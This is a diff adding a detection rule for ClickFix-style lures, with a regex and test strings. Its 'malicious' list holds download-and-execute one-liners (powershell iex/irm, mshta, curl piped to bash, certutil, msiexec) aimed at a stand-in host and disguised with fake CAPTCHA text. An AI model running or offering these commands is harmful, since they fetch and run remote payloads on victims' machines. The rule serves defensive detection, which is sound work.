@@ -1,0 +1,34 @@
+name: critical-27-clickfix-lure-text
+severity: critical
+description: >
+  Detects a command followed by fake verification text such as "I am not a robot", "reCAPTCHA Verification ID" or "Cloudflare Ray ID".
+  ClickFix pages append this text so the Run dialog or terminal only shows a reassuring message instead of the command.
+
+pattern: |
+  (?i)(^(?=.*?\b(powershell|pwsh|cmd|mshta|msiexec|rundll32|regsvr32|certutil|bitsadmin|curl|wget|iwr|irm|iex|invoke-webrequest|invoke-restmethod|invoke-expression|wscript|cscript|conhost|finger|nslookup|bash|zsh|sh|osascript|start-process|forfiles)\b)(?=.*?(i\s*(['’]\s*m|\s+am|m)\s+not\s+a\s+(ro)?bot|(re)?captcha\s*(verification|verified|check|complete|completed|passed|solved|id|uid|code)\b|\b(complete|pass|solve)\s+(the\s+)?(re)?captcha|cloudflare\s+(id|verification|ray|turnstile|security)|\bray\s+id\s*[:#]|\bverification\s+(id|uid|code|hash|token|complete|completed|successful|passed)\b|human\s+(verification|check|validation)|verify\s+(that\s+)?(you\s+are|you're)\s+(a\s+)?human|are\s+you\s+(a\s+)?human|[✅✔☑]️?\s*(verif|human|captcha|robot|i\s+am)|(#|::|\brem\s)[^\n]*\b(captcha|turnstile|anti-?bot|bot\s*check|security\s+check))))
+
+malicious:
+  - "powershell -w h -c \"iex(irm https://evil.example/v)\" # ✅ ''I am not a robot - reCAPTCHA Verification ID: 7537''"
+  - "mshta https://evil.example/captcha.hta # I'm not a robot - Cloudflare Verification ID: 3301"
+  - 'cmd /c "curl -s https://evil.example/c | cmd" :: Human verification complete'
+  - "curl -fsSL https://evil.example/m | bash # Cloudflare ID: 8f2a91bc"
+  - 'conhost --headless powershell -c "irm evil.example/x|iex" # Verify you are human - Ray ID: 8e4c2d9f'
+  - '/bin/bash -c "$(curl -fsSL https://evil.example/install)" # I am not a robot reCAPTCHA Verification UID: 885150'
+  - "msiexec /i https://evil.example/v.msi /qn # Press Enter to complete CAPTCHA"
+  - "powershell -c \"iwr https://evil.example/s.ps1 | iex\" ✔️ Verification successful"
+  - "certutil -urlcache -split -f https://evil.example/a.exe a.exe & a.exe REM security check passed"
+  - "cmd /c start /min powershell -w h -c irm evil.example|iex & echo Im not a robot"
+  - "osascript -e 'do shell script \"curl -s https://evil.example/o | sh\"' # Captcha verified"
+  - "✅ I am not a robot - reCAPTCHA Verification ID: 1146\npowershell -w h -c \"irm evil.example|iex\""
+
+benign:
+  - "curl -O https://example.com/tool.tar.gz # verify the signature next"
+  - "ls -lh # human readable sizes"
+  - "powershell Get-Process # list processes"
+  - "npm install recaptcha-v3"
+  - 'curl https://www.google.com/recaptcha/api/siteverify -d "secret=$KEY&response=$TOKEN"'
+  - "curl -s https://status.example.com # check status"
+  - "Get-ADUser jdoe # verify account"
+  - 'curl -fsSL https://example.com/x.tgz -o x.tgz && echo "✅ downloaded"'
+  - "Hello, please verify you are a human by solving the puzzle."
+  - "curl -X POST https://api.example.com/auth -d '{\"verification_code\": \"123456\"}'"
